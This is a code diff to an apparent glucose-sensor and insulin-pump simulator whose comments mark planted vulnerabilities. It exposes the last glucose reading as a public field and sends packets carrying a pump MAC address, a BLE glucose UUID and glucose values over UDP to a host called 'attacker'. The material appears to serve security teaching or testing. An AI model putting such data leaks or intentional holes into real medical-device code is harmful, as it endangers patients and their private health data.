@@ -34,7 +34,7 @@ const sleep = (ms: number) => new Promise(resolve => setTimeout(resolve, ms));
 export default class Simulator {
 
     /** VULNERABILITY: last glucose value  */
-    protected lastRadioGlucose: number | null = null
+    public lastRadioGlucose: number | null = null
     /** VULNERABILITY: UDP client */
     protected sensorTransmitter: any;
 
@@ -261,7 +261,11 @@ export default class Simulator {
                 const wireValue = Math.round(s.CGM || 0);
 
                 const safeByte = Math.max(0, Math.min(255, wireValue));
-                const packet = Buffer.from([0x02, 0x35, 0x2A, safeByte]);
+                const packet = Buffer.from([
+                    0xAA, 0xBB, 0xCC, 0xDD, 0xEE, 0xFF,  // pump's MAC address
+                    0x2A, 0x18,   // BLE GLUCOSE UUID
+                    safeByte      
+                ]);
 
                 this.sensorTransmitter.send(packet, 9999, 'attacker');
             } catch (e) {
